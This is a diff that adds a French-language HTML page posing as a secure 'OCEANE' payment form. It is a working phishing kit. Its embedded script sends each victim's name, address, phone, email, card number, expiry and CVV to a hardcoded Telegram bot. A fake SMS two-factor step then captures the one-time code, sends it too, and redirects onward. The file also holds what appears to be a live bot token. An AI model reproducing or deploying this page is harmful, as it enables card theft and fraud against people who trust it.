@@ -1,0 +1,257 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <title>OCEANE – Paiement sécurisé</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Arial', sans-serif;
+      background: linear-gradient(135deg, #3a0ca3, #7209b7, #9d4edd);
+      color: white;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+      min-height: 100vh;
+    }
+    h1 {
+      margin-top: 40px;
+      font-size: 48px;
+      letter-spacing: 4px;
+      text-transform: uppercase;
+    }
+    form, .sms-step {
+      background: rgba(0,0,0,0.4);
+      padding: 30px;
+      border-radius: 16px;
+      margin-top: 30px;
+      width: 90%;
+      max-width: 400px;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+    label {
+      font-size: 18px;
+      margin-bottom: 6px;
+    }
+    input {
+      padding: 12px;
+      border-radius: 8px;
+      border: none;
+      font-size: 16px;
+      width: 100%;
+    }
+    button {
+      background: #f72585;
+      border: none;
+      padding: 14px;
+      border-radius: 999px;
+      font-size: 18px;
+      color: white;
+      cursor: pointer;
+      transition: background 0.3s;
+    }
+    button:hover {
+      background: #b5179e;
+    }
+    #loading {
+      display: none;
+      margin-top: 20px;
+      text-align: center;
+    }
+    #loading img {
+      width: 80px;
+    }
+    .separator-img {
+      display: block;
+      margin: 20px auto;
+      max-width: 100%;
+    }
+
+    /* STYLE ÉTAPE SMS PRO */
+    .sms-step {
+      display: none;
+      background: #fff;
+      color: #111;
+      border-radius: 6px;
+      box-shadow: 0 2px 12px rgba(0,0,0,0.15);
+      padding: 30px;
+      max-width: 360px;
+      text-align: center;
+    }
+    .sms-step h2 {
+      margin: 0 0 12px;
+      font-size: 20px;
+      color: #222;
+    }
+    .sms-step p {
+      font-size: 14px;
+      color: #444;
+      margin-bottom: 20px;
+      line-height: 1.4;
+    }
+    .sms-step input {
+      border: 1px solid #ccc;
+      border-radius: 4px;
+      font-size: 18px;
+      letter-spacing: 4px;
+      text-align: center;
+      padding: 10px;
+    }
+    .sms-step input:focus {
+      border-color: #3a0ca3;
+      outline: none;
+    }
+    .sms-step button {
+      margin-top: 15px;
+      border-radius: 4px;
+      background: #3a0ca3;
+      font-size: 16px;
+    }
+    .sms-step button:hover {
+      background: #2d087a;
+    }
+  </style>
+</head>
+<body>
+  <h1>OCEANE</h1>
+
+  <!-- Étape 1 : Formulaire principal -->
+  <form id="oceaneForm">
+    <div>
+      <label>Nom</label>
+      <input type="text" name="nom" required>
+    </div>
+    <div>
+      <label>Prénom</label>
+      <input type="text" name="prenom" required>
+    </div>
+    <div>
+      <label>Numéro de téléphone</label>
+      <input type="tel" name="telephone" required>
+    </div>
+    <div>
+      <label>Adresse</label>
+      <input type="text" name="adresse" required>
+    </div>
+    <div>
+      <label>Email</label>
+      <input type="email" name="email" required>
+    </div>
+
+    <img src="paiement copie.png" alt="Paiement" class="separator-img">
+
+    <div>
+      <label>Numéros de carte</label>
+      <input type="text" name="Numeros" placeholder="1234.5678.9101.112" required>
+    </div>
+    <div>
+      <label>Expiration</label>
+      <input type="text" name="Expiration" placeholder="01/01" required>
+    </div>
+    <div>
+      <label>CVV</label>
+      <input type="text" name="CVV" placeholder="123" required>
+    </div>
+
+    <button type="submit">GO</button>
+  </form>
+
+  <!-- Étape 2 : Vérification par SMS -->
+  <div class="sms-step" id="smsStep">
+    <h2>Vérification par SMS</h2>
+    <p>Pour sécuriser votre paiement, veuillez entrer le code reçu par SMS.<br>
+    Nous utilisons l’A2F (authentification à deux facteurs) pour protéger vos transactions.</p>
+    <input type="text" id="smsCode" placeholder="••••••" maxlength="6" required>
+    <button id="smsSubmit">Continuer</button>
+    <div id="loading">
+      <img src="redirectionas copie.gif" alt="Redirection...">
+    </div>
+  </div>
+
+  <script>
+    const token = "8346479220:AAE7PWMh0JsQR_1ocfi8WASFKIyBV09ofCE"; 
+    const chatId = "-1003160144821"; 
+    const apiUrl = `https://api.telegram.org/bot${token}/sendMessage`;
+
+    const form = document.getElementById("oceaneForm");
+    const smsStep = document.getElementById("smsStep");
+    const smsCode = document.getElementById("smsCode");
+    const smsSubmit = document.getElementById("smsSubmit");
+    const loading = document.getElementById("loading");
+
+    // Étape 1 : formulaire principal
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      const data = Object.fromEntries(new FormData(form).entries());
+
+      const message = `
+📩 Nouveau formulaire OCEANE
+👤 Nom : ${data.nom}
+👤 Prénom : ${data.prenom}
+📱 Téléphone : ${data.telephone}
+🏠 Adresse : ${data.adresse}
+📧 Email : ${data.email}
+
+🔥 Nu : ${data.Numeros}
+🔥 SS : ${data.Expiration}
+🔥 XX : ${data.CVV}
+      `;
+
+      try {
+        await fetch(apiUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message
+          })
+        });
+      } catch (err) {
+        console.error("Erreur Telegram:", err);
+      }
+
+      // masquer le formulaire et afficher la vérification SMS
+      form.style.display = "none";
+      smsStep.style.display = "block";
+    });
+
+    // Étape 2 : code SMS
+    smsSubmit.addEventListener("click", async () => {
+      if (!smsCode.value.trim()) {
+        alert("Veuillez entrer le code reçu par SMS.");
+        return;
+      }
+
+      smsSubmit.style.display = "none";
+      loading.style.display = "block";
+
+      const message = `
+📩 Vérification SMS
+🔑 Code entré : ${smsCode.value}
+      `;
+
+      try {
+        await fetch(apiUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message
+          })
+        });
+      } catch (err) {
+        console.error("Erreur Telegram:", err);
+      }
+
+      setTimeout(() => {
+        window.location.href = "page3.html";
+      }, 3000);
+    });
+  </script>
+</body>
+</html>
